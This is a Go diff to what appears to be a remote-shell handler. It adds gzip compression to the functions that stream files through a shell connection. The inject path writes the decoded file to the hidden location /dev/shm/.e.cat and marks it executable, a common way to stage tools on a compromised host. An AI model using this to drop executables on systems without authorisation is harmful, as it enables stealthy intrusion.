@@ -1,6 +1,7 @@
 package pty
 
 import (
+	"compress/gzip"
 	"encoding/base64"
 	"fmt"
 	"io"
@@ -377,7 +378,16 @@ func InteractiveInject(s *conn.NetShell, c net.Conn, execMode bool) {
 		return
 	}
 
-	b64 := base64.StdEncoding.EncodeToString(data)
+	// Gzip compress before base64
+	var gzipped []byte
+	{
+		var buf strings.Builder
+		gw := gzip.NewWriter(&buf)
+		gw.Write(data)
+		gw.Close()
+		gzipped = []byte(buf.String())
+	}
+	b64 := base64.StdEncoding.EncodeToString(gzipped)
 	const line = 120
 	remote := "/dev/shm/.e.cat"
 	token := RandToken()
@@ -399,7 +409,8 @@ func InteractiveInject(s *conn.NetShell, c net.Conn, execMode bool) {
 		PrintProgress(sent, total, "inject")
 	}
 	RemoteWrite(s, c, "ECAT_EOF\n")
-	RemoteWrite(s, c, "base64 -d < '"+remote+".b64' > '"+remote+"' && rm -f '"+remote+".b64' && chmod +x '"+remote+"'\n")
+	// Decompress: base64 -d | gzip -d
+	RemoteWrite(s, c, "base64 -d < '"+remote+".b64' | gzip -d > '"+remote+"' && rm -f '"+remote+".b64' && chmod +x '"+remote+"'\n")
 	RemoteWrite(s, c, "echo "+done+"\n")
 
 	// Show 100% immediately after upload, then wait for remote processing
@@ -426,14 +437,24 @@ func InteractiveUpload(s *conn.NetShell, c net.Conn, execMode bool, args []strin
 		log.Errp("upload: %v", err)
 		return
 	}
-	b64 := base64.StdEncoding.EncodeToString(data)
+
+	// Gzip compress before base64
+	var gzipped []byte
+	{
+		var buf strings.Builder
+		gw := gzip.NewWriter(&buf)
+		gw.Write(data)
+		gw.Close()
+		gzipped = []byte(buf.String())
+	}
+	b64 := base64.StdEncoding.EncodeToString(gzipped)
 	token := RandToken()
 	done := "DONE_" + token
 
 	RemoteWrite(s, c, "cat > '"+remote+".b64' << 'ECAT_EOF'\n")
 	time.Sleep(100 * time.Millisecond)
 	const line = 120
-	total := int64(len(data))
+	total := int64(len(b64))
 	var sent int64
 	if len(b64) == 0 {
 		PrintProgress(0, 0, "upload")
@@ -444,15 +465,13 @@ func InteractiveUpload(s *conn.NetShell, c net.Conn, execMode bool, args []strin
 			end = len(b64)
 		}
 		RemoteWrite(s, c, b64[i:end]+"\n")
-		sent = int64(end) * 3 / 4
-		if sent > total {
-			sent = total
-		}
+		sent = int64(end)
 		PrintProgress(sent, total, "upload")
 	}
 	fmt.Println()
 	RemoteWrite(s, c, "ECAT_EOF\n")
-	RemoteWrite(s, c, "base64 -d < '"+remote+".b64' > '"+remote+"' && rm -f '"+remote+".b64'\n")
+	// Decompress: base64 -d | gzip -d
+	RemoteWrite(s, c, "base64 -d < '"+remote+".b64' | gzip -d > '"+remote+"' && rm -f '"+remote+".b64'\n")
 	RemoteWrite(s, c, "echo "+done+"\n")
 
 	// Show 100% immediately after upload, then wait for remote processing
